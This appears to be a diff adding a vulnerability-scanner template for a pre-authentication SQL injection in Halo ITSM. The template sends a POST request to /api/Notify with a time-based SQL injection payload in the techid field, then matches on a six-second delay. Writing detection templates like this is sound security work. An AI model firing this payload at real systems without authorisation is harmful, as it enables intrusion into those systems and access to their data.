@@ -1,0 +1,24 @@
+id: halo-tism-sqli
+info:
+  name: Halo ITSM - Pre-Authentication SQL Injection
+  severity: critical
+  tags:
+  - halo
+  - itsm
+  - sqli
+  - time-based-sqli
+  - vuln
+requests:
+- raw:
+  - "@timeout: 20s\nPOST /api/Notify HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\n  \"sessionid\": \"\
+    {{randstr}}\",\n  \"tracking0\": \"{{string}}\",\n  \"techid\": \"1;waitfor delay '0:0:6'--\",\n  \"pickuptime\": \"2025-03-03T10:00:00\"\
+    ,\n  \"lastactiontime\": \"2025-03-03T10:00:00\",\n  \"chatlog\": \"{{randstr}}\"\n}\n"
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=6
+    - status_code == 200
+    - contains(content_type, "application/json")
+    - contains(body, "ok")
+    condition: and
